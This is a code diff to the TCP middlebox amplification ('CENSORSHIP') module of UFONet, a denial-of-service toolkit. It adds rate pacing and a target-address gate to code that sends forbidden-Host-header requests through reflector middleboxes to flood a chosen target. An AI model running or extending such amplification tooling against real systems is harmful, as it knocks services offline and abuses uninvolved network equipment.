@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -32,7 +33,8 @@ FORBIDDEN_HTTP_REQ = (
     b'\r\n'
 )
 
-def censorshipize(target_ip, rounds):
+def censorshipize(target_ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -44,6 +46,7 @@ def censorshipize(target_ip, rounds):
             warn_placeholders("CENSORSHIP", middlebox_file, kind="middlebox")
             return
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [CENSORSHIP] Triggering 'middlebox' ["+str(n)+"] via forbidden Host header! -> [SLOWING!]")
             for r in reflectors:
@@ -61,23 +64,13 @@ def censorshipize(target_ip, rounds):
         print("[Error] [AI] [CENSORSHIP] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MIDDLEBOX(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP Middlebox Amplification (CENSORSHIP) is ready to fire: [", rounds, "middleboxes ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [CENSORSHIP] Targeting 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [CENSORSHIP] " + str(_gate))
             return
-        censorshipize(ip, rounds)
+        censorshipize(ip, rounds, cfg)
